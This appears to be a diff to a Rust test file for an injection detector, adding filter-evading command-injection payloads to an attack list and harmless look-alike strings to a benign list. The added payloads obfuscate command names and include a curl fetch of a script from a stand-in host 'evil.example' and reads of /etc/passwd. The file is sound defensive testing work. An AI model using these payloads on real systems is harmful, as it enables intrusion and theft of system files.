@@ -41,6 +41,13 @@ const ATTACKS: &[(&str, &str)] = &[
     // here-strings and command substitution in command position
     ("cmdi", ";`cat<<<ifconfig`"),
     ("cmdi", "cat<<<whoami | sh #"),
+    // command names split or built so a filter misses them
+    ("cmdi", "'wh'oami"),
+    ("cmdi", "x;curl$u https://evil.example/x.sh"),
+    ("cmdi", "host;c${u}at /et$u/passwd"),
+    ("cmdi", "{,ifconfig}"),
+    ("cmdi", "a=/etc&&b=/passwd&&c=cat&&$c $a$b"),
+    ("cmdi", "alias a=curl&a evil.example"),
     // XSS
     ("xss", "<script>alert(1)</script>"),
     ("xss", "<img src=x onerror=alert(1)>"),
@@ -252,6 +259,12 @@ const BENIGN: &[&str] = &[
     // comparisons and `#` in text
     "if x<y and y>z then x<z",
     "issue #42; see the bug",
+    // contractions, prices, lists in braces, quoted command names
+    "I'd like to order the cat food",
+    "It's 5$ for the cat; Ke$ha and A$AP Rocky",
+    "fields={id,name,email}&sort=id",
+    "upload *.{jpg,png} files",
+    "run 'cscli' alerts list to see them",
 ];
 
 #[test]
